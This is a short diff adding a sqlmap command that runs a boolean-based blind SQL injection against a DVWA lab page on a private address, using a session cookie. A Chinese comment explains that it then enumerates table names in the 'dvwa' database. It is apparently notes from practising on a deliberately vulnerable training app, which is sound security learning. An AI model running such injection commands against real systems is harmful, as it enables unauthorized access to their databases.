@@ -1,0 +1,3 @@
+python sqlmap.py -u "http://172.17.0.13:13410/vulnerabilities/sqli_blind/?id=1&Submit=Submit#" --cookie="security=low; PHPSESSID=ldbfnudfopfremu76bb8di9l13" --technique=B --prefix="'" --batch -D dvwa --tables
+
+随后用-D指定数据库dvwa，用--tables爆表名
